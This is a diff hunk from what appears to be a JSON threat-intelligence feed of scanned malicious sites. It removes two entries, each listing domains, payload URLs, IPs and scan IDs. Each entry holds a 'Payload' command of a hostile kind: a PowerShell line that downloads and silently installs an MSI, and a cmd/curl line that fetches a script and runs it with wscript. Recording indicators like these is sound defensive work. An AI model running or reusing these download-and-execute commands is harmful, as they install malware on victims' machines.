@@ -2615,49 +2615,5 @@
     ],
     "ReportId": "cmxpjt33f00ha0oml1flrjur7",
     "ScannedAt": "2026-12-16T03:05:51.138000+00:00"
-  },
-  {
-    "UrlDomain": "scorpionlegal.net",
-    "DeliveryUrl": [
-      "rosrefurboss.com",
-      "1trues.com"
-    ],
-    "PayloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "IP": [
-      "75.98.175.85"
-    ],
-    "Related": [
-      {
-        "Value": "https://rosrefurboss.com/inline.php",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "ReportId": "cmxpjks6500g70omlqqcyi7a8",
-    "ScannedAt": "2026-12-16T02:59:23.749000+00:00"
-  },
-  {
-    "UrlDomain": "www.unleashedfamily.com",
-    "DeliveryUrl": [
-      "portaldrive7862.com"
-    ],
-    "PayloadUrl": [
-      "https://portaldrive7862.com/ue/r/p3FgARHL"
-    ],
-    "IP": [
-      "141.193.213.20"
-    ],
-    "Related": [],
-    "Payload": "cmd /c curl.exe -q -sSL --http1.1 --ssl-no-revoke -m90 --proxy-anyauth -U : \"https://portaldrive7862[.]com/ue/r/p3FgARHL\" -o \"%TEMP%\\p3FgARHL.txt\" && wscript //nologo //e:jscript \"%TEMP%\\p3FgARHL.txt\"",
-    "ResolvedDownloadUrl": [
-      "https://portaldrive7862.com/ue/r/p3FgARHL"
-    ],
-    "ReportId": "cmxpiu34800bt0omlh6nx31ul",
-    "ScannedAt": "2026-12-16T02:38:38.137000+00:00"
   }
 ]
